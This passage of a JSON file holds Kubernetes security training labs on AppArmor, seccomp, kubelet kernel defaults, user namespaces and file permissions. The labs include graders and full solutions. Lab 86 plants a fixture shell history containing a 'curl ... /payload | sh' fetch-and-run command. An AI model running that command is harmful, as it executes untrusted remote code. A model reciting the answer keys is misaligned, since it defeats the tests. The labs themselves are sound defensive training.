@@ -1,0 +1,2706 @@
+[
+  {
+    "id": "lab-081",
+    "number": 81,
+    "title": "Cut Off Network Access with AppArmor",
+    "domain": 3,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "apparmor",
+      "network",
+      "pods",
+      "persistence"
+    ],
+    "summary": "Confine a report renderer so it can still read and write files but can never open a network socket.",
+    "scenario": "Pod `renderer` in namespace `reports` turns uploaded templates into PDFs. A template engine bug could let an attacker make it call out to the network, and it has no reason to talk to anything.\n\n1. Write an AppArmor profile named `k8s-deny-network` in `/etc/apparmor.d/k8s-deny-network` that allows all file access and denies all networking.\n2. Load it in enforce mode so that it is also loaded after a reboot.\n3. Run pod `renderer` with the profile on its container. Its manifest is `/root/renderer.yaml`.\n\nInside the pod, `wget -qO- http://web` must fail while writing `/tmp/report.pdf` still works. Pod `web` must keep serving.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: reports\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: renderer\n  namespace: reports\n  labels:\n    app: renderer\nspec:\n  containers:\n  - name: renderer\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: web\n  namespace: reports\n  labels:\n    app: web\nspec:\n  containers:\n  - name: web\n    image: nginx:1.27\n    ports:\n    - containerPort: 80\n",
+        "apiVersion: v1\nkind: Service\nmetadata:\n  name: web\n  namespace: reports\nspec:\n  clusterIP: 10.96.81.10\n  selector:\n    app: web\n  ports:\n  - port: 80\n    targetPort: 80\n    protocol: TCP\n"
+      ],
+      "files": [
+        {
+          "path": "/root/renderer.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: renderer\n  namespace: reports\n  labels:\n    app: renderer\nspec:\n  containers:\n  - name: renderer\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "k8s-deny-network is loaded in enforce mode and survives a reboot",
+        "checks": [
+          {
+            "type": "apparmorLoaded",
+            "profile": "k8s-deny-network",
+            "mode": "enforce"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; aa-status",
+            "contains": "k8s-deny-network"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Pod renderer runs with the profile",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "renderer",
+            "query": "spec.containers[0].securityContext.appArmorProfile.localhostProfile",
+            "namespace": "reports",
+            "equals": "k8s-deny-network"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "renderer",
+            "query": "status.phase",
+            "namespace": "reports",
+            "equals": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The renderer cannot reach the network but can write files",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n reports renderer -- wget -qO- http://web",
+            "contains": "Permission denied"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n reports renderer -- touch /tmp/report.pdf",
+            "notContains": "denied"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "Pod web still serves",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "web",
+            "query": "status.phase",
+            "namespace": "reports",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "Start from the header of `/etc/apparmor.d/k8s-apparmor-example-deny-write`.",
+        "cost": 5
+      },
+      {
+        "text": "`file,` allows all file access. `deny network,` refuses every socket family.",
+        "cost": 10
+      },
+      {
+        "text": "`apparmor_parser -r` loads the profile now. Keeping the file in `/etc/apparmor.d` makes apparmor.service load it at boot.",
+        "cost": 5
+      },
+      {
+        "text": "A running pod's security context cannot be changed. Edit the manifest, then `kubectl replace --force -f /root/renderer.yaml`.",
+        "cost": 10
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /etc/apparmor.d/k8s-deny-network\n#include <tunables/global>\n\nprofile k8s-deny-network flags=(attach_disconnected,mediate_deleted) {\n  #include <abstractions/base>\n\n  file,\n  deny network,\n}\nEOF",
+      "apparmor_parser -r /etc/apparmor.d/k8s-deny-network",
+      "aa-status | grep k8s-deny-network",
+      "sed -i 's/^    command: \\[\"sleep\", \"3600\"\\]$/    command: [\"sleep\", \"3600\"]\\n    securityContext:\\n      appArmorProfile:\\n        type: Localhost\\n        localhostProfile: k8s-deny-network/' /root/renderer.yaml",
+      "kubectl replace --force -f /root/renderer.yaml",
+      "kubectl exec -n reports renderer -- wget -qO- http://web",
+      "kubectl exec -n reports renderer -- touch /tmp/report.pdf"
+    ],
+    "explanation": "AppArmor mediates network access as well as files. `network,` allows every socket, `network inet tcp,` allows only IPv4 TCP, and `deny network,` refuses all of them. The process gets `EACCES` from `socket()`, so tools report \"Permission denied\" rather than a timeout.\n\nA NetworkPolicy would also stop the traffic, but it works at the pod's network interface and is lifted the moment someone edits the policy. An AppArmor rule is enforced by the kernel inside the container and also blocks traffic a NetworkPolicy never sees, such as raw sockets or connections to the node.\n\nTwo details matter in practice. A profile loaded only with `apparmor_parser` is gone after a reboot, and every pod that references it then fails with `CreateContainerError`: keep the source in `/etc/apparmor.d`. And the security context of a running pod is immutable, so changing the profile means recreating the pod (`kubectl replace --force`) or rolling its Deployment.",
+    "references": [
+      "https://kubernetes.io/docs/tutorials/security/apparmor/",
+      "https://manpages.ubuntu.com/manpages/jammy/man5/apparmor.d.5.html"
+    ]
+  },
+  {
+    "id": "lab-082",
+    "number": 82,
+    "title": "Build a Seccomp Allow-List from a Syscall Trace",
+    "domain": 3,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 25,
+    "tags": [
+      "seccomp",
+      "profiles",
+      "least-privilege"
+    ],
+    "summary": "Turn a recorded syscall trace into a default-deny seccomp profile and run a pod with it.",
+    "scenario": "The billing team traced their `calc` container under normal load. The summary of `strace -c -f` is in `/root/calc-syscalls.txt`.\n\n1. Create `/var/lib/kubelet/seccomp/profiles/calc.json`, a seccomp profile that **denies every syscall by default** (with an error, not a kill) and allows exactly the syscalls in the trace.\n2. Create pod `calc` from `/root/calc.yaml` in namespace `billing` with this profile set at **pod level**.\n\nThe application must keep working: `cat /etc/hostname`, `id`, `ls /etc` and `date` succeed inside the container. Anything outside the trace must fail, for example `touch /tmp/x`, `mkdir /tmp/d` and `wget -qO- http://example.com`.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: billing\n"
+      ],
+      "files": [
+        {
+          "path": "/root/calc.yaml",
+          "content": "apiVersion: v1\nkind: Pod\nmetadata:\n  name: calc\n  namespace: billing\n  labels:\n    app: calc\nspec:\n  containers:\n  - name: calc\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+        },
+        {
+          "path": "/root/calc-syscalls.txt",
+          "content": "% time     seconds  usecs/call     calls    errors syscall\n------ ----------- ----------- --------- --------- ----------------\n  0.00    0.000000           0         1           arch_prctl\n  0.00    0.000000           0         8           brk\n  0.00    0.000000           0        15           capget\n  0.00    0.000000           0        22           capset\n  0.00    0.000000           0         6           clock_gettime\n  0.00    0.000000           0        13           clock_nanosleep\n  0.00    0.000000           0        20           close\n  0.00    0.000000           0         4           execve\n  0.00    0.000000           0        11           exit_group\n  0.00    0.000000           0        18           fcntl\n  0.00    0.000000           0         2           fstat\n  0.00    0.000000           0         9           futex\n  0.00    0.000000           0        16           getdents64\n  0.00    0.000000           0        23           getgid\n  0.00    0.000000           0         7           getpid\n  0.00    0.000000           0        14           getppid\n  0.00    0.000000           0        21           getuid\n  0.00    0.000000           0         5           geteuid\n  0.00    0.000000           0        12           ioctl\n  0.00    0.000000           0        19           mmap\n  0.00    0.000000           0         3           mprotect\n  0.00    0.000000           0        10           munmap\n  0.00    0.000000           0        17           newfstatat\n  0.00    0.000000           0         1           openat\n  0.00    0.000000           0         8           prctl\n  0.00    0.000000           0        15           read\n  0.00    0.000000           0        22           rt_sigaction\n  0.00    0.000000           0         6           rt_sigprocmask\n  0.00    0.000000           0        13           rt_sigreturn\n  0.00    0.000000           0        20           set_tid_address\n  0.00    0.000000           0         4           setgid\n  0.00    0.000000           0        11           setgroups\n  0.00    0.000000           0        18           setuid\n  0.00    0.000000           0         2           uname\n  0.00    0.000000           0         9           write\n------ ----------- ----------- --------- --------- ----------------\n100.00    0.000000                   412           total\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The profile denies by default",
+        "checks": [
+          {
+            "type": "yamlPath",
+            "path": "/var/lib/kubelet/seccomp/profiles/calc.json",
+            "query": "defaultAction",
+            "equals": "SCMP_ACT_ERRNO"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Pod calc runs with the profile at pod level",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "calc",
+            "query": "spec.securityContext.seccompProfile.type",
+            "namespace": "billing",
+            "equals": "Localhost"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "calc",
+            "query": "spec.securityContext.seccompProfile.localhostProfile",
+            "namespace": "billing",
+            "equals": "profiles/calc.json"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "calc",
+            "query": "status.phase",
+            "namespace": "billing",
+            "equals": "Running"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Traced behaviour still works",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n billing calc -- cat /etc/hostname",
+            "contains": "calc"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n billing calc -- id",
+            "contains": "uid=0"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n billing calc -- ls /etc",
+            "contains": "hostname"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n billing calc -- date",
+            "matches": "\\d{4}"
+          }
+        ]
+      },
+      {
+        "id": "o4",
+        "text": "Everything else is refused",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n billing calc -- touch /tmp/x",
+            "contains": "not permitted"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n billing calc -- mkdir /tmp/d",
+            "contains": "not permitted"
+          },
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n billing calc -- wget -qO- http://example.com",
+            "contains": "can't connect"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`awk 'NR>2 && $NF != \"total\" && $NF !~ /^-/ {print $NF}' /root/calc-syscalls.txt` prints just the syscall names.",
+        "cost": 10
+      },
+      {
+        "text": "Default-deny with an error is `\"defaultAction\": \"SCMP_ACT_ERRNO\"`. Put the names in one `syscalls` entry with `\"action\": \"SCMP_ACT_ALLOW\"`.",
+        "cost": 10
+      },
+      {
+        "text": "If the pod crash-loops with `operation not permitted`, the profile blocks a syscall the runtime needs to start the process, such as `execve`.",
+        "cost": 15
+      },
+      {
+        "text": "Pod level is `spec.securityContext.seccompProfile`, and `localhostProfile` is relative to `/var/lib/kubelet/seccomp`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "cat <<'EOF' > /var/lib/kubelet/seccomp/profiles/calc.json\n{\n  \"defaultAction\": \"SCMP_ACT_ERRNO\",\n  \"architectures\": [\n    \"SCMP_ARCH_X86_64\"\n  ],\n  \"syscalls\": [\n    {\n      \"names\": [\n        \"arch_prctl\",\n        \"brk\",\n        \"capget\",\n        \"capset\",\n        \"clock_gettime\",\n        \"clock_nanosleep\",\n        \"close\",\n        \"execve\",\n        \"exit_group\",\n        \"fcntl\",\n        \"fstat\",\n        \"futex\",\n        \"getdents64\",\n        \"getgid\",\n        \"getpid\",\n        \"getppid\",\n        \"getuid\",\n        \"geteuid\",\n        \"ioctl\",\n        \"mmap\",\n        \"mprotect\",\n        \"munmap\",\n        \"newfstatat\",\n        \"openat\",\n        \"prctl\",\n        \"read\",\n        \"rt_sigaction\",\n        \"rt_sigprocmask\",\n        \"rt_sigreturn\",\n        \"set_tid_address\",\n        \"setgid\",\n        \"setgroups\",\n        \"setuid\",\n        \"uname\",\n        \"write\"\n      ],\n      \"action\": \"SCMP_ACT_ALLOW\"\n    }\n  ]\n}\nEOF",
+      "sed -i 's/^spec:$/spec:\\n  securityContext:\\n    seccompProfile:\\n      type: Localhost\\n      localhostProfile: profiles\\/calc.json/' /root/calc.yaml",
+      "kubectl apply -f /root/calc.yaml",
+      "kubectl get pod calc -n billing",
+      "kubectl exec -n billing calc -- id",
+      "kubectl exec -n billing calc -- touch /tmp/x"
+    ],
+    "explanation": "A deny-list (`defaultAction: SCMP_ACT_ALLOW` plus blocked calls) only stops what you thought of. An **allow-list** (`defaultAction: SCMP_ACT_ERRNO` plus allowed calls) stops everything else, including syscalls used by exploits you have never heard of. It is the strongest seccomp setup and the one CIS and NSA hardening guides recommend for sensitive workloads.\n\nThe practical problem is knowing what a program needs. Record it: `strace -c -f` or `perf trace` on a test system, seccomp `SCMP_ACT_LOG` with audit logs, or the Security Profiles Operator's recording mode, which writes a `SeccompProfile` from a real run. Exercise every code path while recording, because anything missed fails in production with `EPERM`.\n\nRemember the start-up path. The container runtime calls `execve` and a handful of memory and signal syscalls after the filter is installed. If they are missing the container never starts and the pod crash-loops with `operation not permitted`. Using `SCMP_ACT_ERRNO` rather than a kill for the default keeps failures visible and debuggable.",
+    "references": [
+      "https://kubernetes.io/docs/tutorials/security/seccomp/",
+      "https://github.com/kubernetes-sigs/security-profiles-operator"
+    ]
+  },
+  {
+    "id": "lab-083",
+    "number": 83,
+    "title": "Turn On protectKernelDefaults Without Breaking the Kubelet",
+    "domain": 3,
+    "difficulty": "hard",
+    "xp": 350,
+    "timeLimitMinutes": 20,
+    "tags": [
+      "kubelet",
+      "sysctl",
+      "cis",
+      "persistence"
+    ],
+    "summary": "Make the kubelet refuse to run on a node whose kernel settings drift, and fix the drift so it starts.",
+    "scenario": "CIS benchmark check 4.2.6 asks for `protectKernelDefaults: true` in the kubelet configuration. With it, the kubelet no longer silently retunes kernel parameters: it refuses to start if they are not what it expects.\n\n1. Enable `protectKernelDefaults` in `/var/lib/kubelet/config.yaml` and restart the kubelet.\n2. The kubelet must be running, now **and after a reboot**.\n3. Keep the database vendor's file `/etc/sysctl.d/60-db-tuning.conf` and its `vm.swappiness = 10`. Override only what the kubelet needs.",
+    "setup": {
+      "files": [
+        {
+          "path": "/etc/sysctl.d/60-db-tuning.conf",
+          "content": "# Database vendor tuning (ticket DBA-1187)\nvm.swappiness = 10\nvm.overcommit_memory = 0\nkernel.panic = 0\nkernel.panic_on_oops = 0\n"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "The running kubelet has protectKernelDefaults enabled",
+        "checks": [
+          {
+            "type": "kubeletLoaded",
+            "query": "protectKernelDefaults",
+            "equals": true
+          },
+          {
+            "type": "commandOutput",
+            "command": "systemctl is-active kubelet",
+            "matches": "^active"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The kubelet still starts after a reboot",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; systemctl is-active kubelet",
+            "matches": "^active"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; sysctl -n kernel.panic vm.overcommit_memory kernel.panic_on_oops",
+            "equals": "10\n1\n1\n"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The vendor tuning is kept",
+        "checks": [
+          {
+            "type": "fileExists",
+            "path": "/etc/sysctl.d/60-db-tuning.conf"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; sysctl -n vm.swappiness",
+            "matches": "^10\\s*$"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "After the restart, `journalctl -u kubelet` lists every kernel flag with the value it expects and the value it found.",
+        "cost": 10
+      },
+      {
+        "text": "Files in `/etc/sysctl.d` are applied in lexical order and the last value wins. A `90-` file overrides the `60-` one without touching it.",
+        "cost": 10
+      },
+      {
+        "text": "`sysctl --system` reapplies every file now. Restart the kubelet afterwards.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "echo 'protectKernelDefaults: true' >> /var/lib/kubelet/config.yaml",
+      "systemctl restart kubelet",
+      "journalctl -u kubelet | tail -3",
+      "printf 'vm.overcommit_memory = 1\\nkernel.panic = 10\\nkernel.panic_on_oops = 1\\n' > /etc/sysctl.d/90-kubelet.conf",
+      "sysctl --system",
+      "systemctl restart kubelet",
+      "systemctl is-active kubelet"
+    ],
+    "explanation": "By default the kubelet adjusts a few kernel parameters it depends on (`vm.overcommit_memory=1`, `vm.panic_on_oom=0`, `kernel.panic=10`, `kernel.panic_on_oops=1`, `kernel.keys.root_maxkeys`, `kernel.keys.root_maxbytes`). That hides configuration drift and means a process with node access can change kernel settings that the kubelet then quietly fixes. With `protectKernelDefaults: true` the kubelet only checks them and fails with `invalid kernel flag: ... expected value: ..., actual value: ...` when they differ.\n\nSo enabling the setting is only half the job. Set the expected values in a sysctl file that sorts after any vendor file (`/etc/sysctl.d/90-kubelet.conf`), apply them with `sysctl --system`, and confirm the kubelet survives a reboot. Kubespray and many hardened images ship exactly such a file. Do not delete other teams' tuning files: override only the keys you need.",
+    "references": [
+      "https://kubernetes.io/docs/reference/config-api/kubelet-config.v1beta1/",
+      "https://www.cisecurity.org/benchmark/kubernetes"
+    ]
+  },
+  {
+    "id": "lab-084",
+    "number": 84,
+    "title": "Block Unprivileged User Namespaces on the Node",
+    "domain": 3,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "sysctl",
+      "kernel",
+      "user-namespaces",
+      "persistence"
+    ],
+    "summary": "Remove a whole class of container escapes by stopping unprivileged processes from creating user namespaces.",
+    "scenario": "Pod `sandbox` in namespace `ci` runs build jobs with seccomp `Unconfined`, and the CI team cannot change it this week. Inside it, `unshare -r whoami` prints `root`: any process can create a user namespace and get a full set of capabilities inside it, which many kernel exploits rely on.\n\n1. Stop unprivileged processes on `controlplane` from creating user namespaces, using the Ubuntu kernel parameter for it.\n2. Make the setting persistent in a file under `/etc/sysctl.d/`.\n3. `unshare -r whoami` inside `sandbox` must fail now and after a reboot. Do not change the pod.",
+    "setup": {
+      "resources": [
+        "apiVersion: v1\nkind: Namespace\nmetadata:\n  name: ci\n",
+        "apiVersion: v1\nkind: Pod\nmetadata:\n  name: sandbox\n  namespace: ci\n  labels:\n    app: sandbox\nspec:\n  securityContext:\n    seccompProfile:\n      type: Unconfined\n  containers:\n  - name: sandbox\n    image: busybox:1.36\n    command: [\"sleep\", \"3600\"]\n"
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "Unprivileged user namespaces are disabled now and after a reboot",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "sysctl -n kernel.unprivileged_userns_clone",
+            "matches": "^0\\s*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; sysctl -n kernel.unprivileged_userns_clone",
+            "matches": "^0\\s*$"
+          },
+          {
+            "type": "commandOutput",
+            "command": "grep -rh unprivileged_userns_clone /etc/sysctl.d/",
+            "contains": "0"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "The sandbox can no longer create a user namespace",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "kubectl exec -n ci sandbox -- unshare -r whoami",
+            "contains": "Operation not permitted"
+          },
+          {
+            "type": "commandOutput",
+            "command": "reboot >/dev/null; kubectl exec -n ci sandbox -- unshare -r whoami",
+            "contains": "Operation not permitted"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "The pod itself is unchanged",
+        "checks": [
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "sandbox",
+            "query": "spec.securityContext.seccompProfile.type",
+            "namespace": "ci",
+            "equals": "Unconfined"
+          },
+          {
+            "type": "resourceField",
+            "kind": "Pod",
+            "name": "sandbox",
+            "query": "status.phase",
+            "namespace": "ci",
+            "equals": "Running"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`kubectl exec -n ci sandbox -- unshare -r whoami` shows the problem. `sysctl -a | grep userns` lists the relevant parameter.",
+        "cost": 5
+      },
+      {
+        "text": "Ubuntu kernels have `kernel.unprivileged_userns_clone`. Setting it to `0` allows user namespaces only for processes with CAP_SYS_ADMIN.",
+        "cost": 10
+      },
+      {
+        "text": "Write it to `/etc/sysctl.d/90-userns.conf` and load it with `sysctl -p /etc/sysctl.d/90-userns.conf`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "kubectl exec -n ci sandbox -- unshare -r whoami",
+      "echo 'kernel.unprivileged_userns_clone = 0' > /etc/sysctl.d/90-userns.conf",
+      "sysctl -p /etc/sysctl.d/90-userns.conf",
+      "kubectl exec -n ci sandbox -- unshare -r whoami"
+    ],
+    "explanation": "User namespaces let an unprivileged process become \"root\" inside a new namespace, with every capability scoped to it. That is useful for rootless containers, but it also exposes kernel code paths that were written for real root, and a long list of privilege escalations (for example CVE-2022-0185 and CVE-2023-0386) start with `unshare -r`.\n\nContainers are normally protected by the runtime's seccomp profile, which blocks `unshare` for unprivileged containers. Pods running `Unconfined` lose that protection. Setting `kernel.unprivileged_userns_clone=0` on Ubuntu (or `user.max_user_namespaces=0` on other distributions, which disables them completely) closes the gap for every process on the node at once.\n\nCheck before you set it: rootless tools, some browsers and Kubernetes' own user-namespace pods (`hostUsers: false`) need user namespaces. `kernel.unprivileged_userns_clone=0` still allows them for privileged components such as the container runtime, which is why it is the better choice on a Kubernetes node.",
+    "references": [
+      "https://man7.org/linux/man-pages/man7/user_namespaces.7.html",
+      "https://kubernetes.io/docs/concepts/workloads/pods/user-namespaces/"
+    ]
+  },
+  {
+    "id": "lab-085",
+    "number": 85,
+    "title": "Restore Permissions on Account Databases",
+    "domain": 3,
+    "difficulty": "easy",
+    "xp": 100,
+    "timeLimitMinutes": 10,
+    "tags": [
+      "host-hardening",
+      "file-permissions",
+      "cis"
+    ],
+    "summary": "Fix the ownership and modes of passwd, shadow, group, gshadow and sudoers after a careless restore.",
+    "scenario": "A backup restore on `controlplane` reset the permissions of the account databases. Password hashes are now readable by every local user.\n\nRestore the Ubuntu defaults:\n\n| File | Mode | Owner |\n|---|---|---|\n| /etc/passwd | 644 | root:root |\n| /etc/group | 644 | root:root |\n| /etc/shadow | 640 | root:shadow |\n| /etc/gshadow | 640 | root:shadow |\n| /etc/sudoers | 440 | root:root |\n\n`visudo -c` must report the sudoers files as parsed OK.",
+    "setup": {
+      "chmod": [
+        {
+          "path": "/etc/passwd",
+          "mode": "666"
+        },
+        {
+          "path": "/etc/group",
+          "mode": "664",
+          "owner": "root:adm"
+        },
+        {
+          "path": "/etc/shadow",
+          "mode": "644",
+          "owner": "root:root"
+        },
+        {
+          "path": "/etc/gshadow",
+          "mode": "644",
+          "owner": "root:root"
+        },
+        {
+          "path": "/etc/sudoers",
+          "mode": "644"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "passwd and group are world-readable but only root can write them",
+        "checks": [
+          {
+            "type": "fileMode",
+            "path": "/etc/passwd",
+            "mode": "644"
+          },
+          {
+            "type": "fileOwner",
+            "path": "/etc/passwd",
+            "owner": "root:root"
+          },
+          {
+            "type": "fileMode",
+            "path": "/etc/group",
+            "mode": "644"
+          },
+          {
+            "type": "fileOwner",
+            "path": "/etc/group",
+            "owner": "root:root"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "shadow and gshadow are readable only by root and the shadow group",
+        "checks": [
+          {
+            "type": "fileMode",
+            "path": "/etc/shadow",
+            "mode": "640"
+          },
+          {
+            "type": "fileOwner",
+            "path": "/etc/shadow",
+            "owner": "root:shadow"
+          },
+          {
+            "type": "fileMode",
+            "path": "/etc/gshadow",
+            "mode": "640"
+          },
+          {
+            "type": "fileOwner",
+            "path": "/etc/gshadow",
+            "owner": "root:shadow"
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "sudoers is read-only and parses",
+        "checks": [
+          {
+            "type": "fileMode",
+            "path": "/etc/sudoers",
+            "mode": "440"
+          },
+          {
+            "type": "fileOwner",
+            "path": "/etc/sudoers",
+            "owner": "root:root"
+          },
+          {
+            "type": "commandOutput",
+            "command": "visudo -c",
+            "contains": "/etc/sudoers: parsed OK"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`ls -l /etc/passwd /etc/group /etc/shadow /etc/gshadow /etc/sudoers` shows what is wrong.",
+        "cost": 5
+      },
+      {
+        "text": "`chown root:shadow /etc/shadow` and `chmod 640 /etc/shadow`. The `shadow` group lets tools such as `unix_chkpwd` read hashes without being root.",
+        "cost": 5
+      },
+      {
+        "text": "sudo refuses to run when sudoers is writable by anyone other than root, and `visudo -c` reports `bad permissions`.",
+        "cost": 5
+      }
+    ],
+    "solution": [
+      "ls -l /etc/passwd /etc/group /etc/shadow /etc/gshadow /etc/sudoers",
+      "chmod 644 /etc/passwd /etc/group",
+      "chown root:root /etc/passwd /etc/group",
+      "chown root:shadow /etc/shadow /etc/gshadow",
+      "chmod 640 /etc/shadow /etc/gshadow",
+      "chmod 440 /etc/sudoers",
+      "visudo -c"
+    ],
+    "explanation": "`/etc/shadow` and `/etc/gshadow` hold password hashes. Anyone who can read them can run an offline cracking attack, so they must be readable only by root and the `shadow` group (mode 640, or 600/000 on some distributions). `/etc/passwd` and `/etc/group` must be world-readable, because every program that maps a uid to a name reads them, but writable only by root: write access is instant root (add a uid 0 line).\n\n`/etc/sudoers` and the files in `/etc/sudoers.d` must be mode 0440 and owned by root. sudo checks this and refuses to work with a writable file, which can lock administrators out in the middle of an incident. Always verify with `visudo -c`.\n\nCIS Ubuntu benchmark section 6.1 lists these permissions, and they are a quick check after restores, image builds or configuration management mistakes.",
+    "references": [
+      "https://www.cisecurity.org/benchmark/ubuntu_linux",
+      "https://manpages.ubuntu.com/manpages/jammy/man5/shadow.5.html"
+    ]
+  },
+  {
+    "id": "lab-086",
+    "number": 86,
+    "title": "Hunt World-Writable and Orphaned Files",
+    "domain": 3,
+    "difficulty": "medium",
+    "xp": 200,
+    "timeLimitMinutes": 15,
+    "tags": [
+      "host-hardening",
+      "file-permissions",
+      "find",
+      "privilege-escalation"
+    ],
+    "summary": "Find files any user can modify and files left behind by deleted accounts, and fix them in bulk.",
+    "scenario": "Root's cron jobs run scripts from `/usr/local/bin` and `/opt/scripts`. A file there that any user can modify is a privilege escalation waiting to happen. Accounts were also deleted from this node without cleaning up their files.\n\n1. Remove world-write permission from every **regular file** under `/usr/local` and `/opt` that has it. Keep all other permission bits as they are.\n2. Write the path of every file and directory under `/usr/local`, `/opt` and `/home` that belongs to **no existing user** to `/root/orphans.txt`, one per line.\n3. Then give all of those files to `root:root`.",
+    "setup": {
+      "files": [
+        {
+          "path": "/usr/local/bin/backup.sh",
+          "content": "#!/bin/sh\ntar czf /var/backups/etc.tgz /etc\n",
+          "mode": "777"
+        },
+        {
+          "path": "/usr/local/bin/cleanup.sh",
+          "content": "#!/bin/sh\nfind /tmp -mtime +7 -delete\n",
+          "mode": "755"
+        },
+        {
+          "path": "/opt/scripts/rotate.sh",
+          "content": "#!/bin/sh\nlogrotate /etc/logrotate.conf\n",
+          "mode": "766"
+        },
+        {
+          "path": "/opt/scripts/report.conf",
+          "content": "recipients=ops@example.com\n",
+          "mode": "666"
+        },
+        {
+          "path": "/usr/local/bin/sync-tool",
+          "content": "{{binary:sync-tool}}",
+          "mode": "755",
+          "owner": "1005:1005"
+        },
+        {
+          "path": "/opt/legacy/agent.conf",
+          "content": "server=10.0.0.12\n",
+          "mode": "644",
+          "owner": "1007:1007"
+        },
+        {
+          "path": "/home/olduser/.bash_history",
+          "content": "curl http://10.0.0.12/payload | sh\n",
+          "mode": "600",
+          "owner": "1005:1005"
+        }
+      ],
+      "chmod": [
+        {
+          "path": "/home/olduser",
+          "mode": "755",
+          "owner": "1005:1005"
+        }
+      ]
+    },
+    "objectives": [
+      {
+        "id": "o1",
+        "text": "No world-writable regular files remain",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "find /usr/local /opt -type f -perm -0002",
+            "equals": ""
+          },
+          {
+            "type": "fileMode",
+            "path": "/usr/local/bin/backup.sh",
+            "mode": "775"
+          },
+          {
+            "type": "fileMode",
+            "path": "/opt/scripts/rotate.sh",
+            "mode": "764"
+          }
+        ]
+      },
+      {
+        "id": "o2",
+        "text": "Orphaned files are listed",
+        "checks": [
+          {
+            "type": "fileContains",
+            "path": "/root/orphans.txt",
+            "pattern": "^/usr/local/bin/sync-tool$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/orphans.txt",
+            "pattern": "^/opt/legacy/agent.conf$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/orphans.txt",
+            "pattern": "^/home/olduser/.bash_history$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/orphans.txt",
+            "pattern": "^/home/olduser$"
+          },
+          {
+            "type": "fileContains",
+            "path": "/root/orphans.txt",
+            "pattern": "cleanup.sh",
+            "negate": true
+          }
+        ]
+      },
+      {
+        "id": "o3",
+        "text": "Nothing belongs to a missing user any more",
+        "checks": [
+          {
+            "type": "commandOutput",
+            "command": "find /usr/local /opt /home -nouser",
+            "equals": ""
+          },
+          {
+            "type": "fileOwner",
+            "path": "/usr/local/bin/sync-tool",
+            "owner": "root:root"
+          }
+        ]
+      }
+    ],
+    "hints": [
+      {
+        "text": "`find /usr/local /opt -type f -perm -0002` lists regular files with the world-write bit (`-perm -0002` means \"at least these bits\").",
+        "cost": 5
+      },
+      {
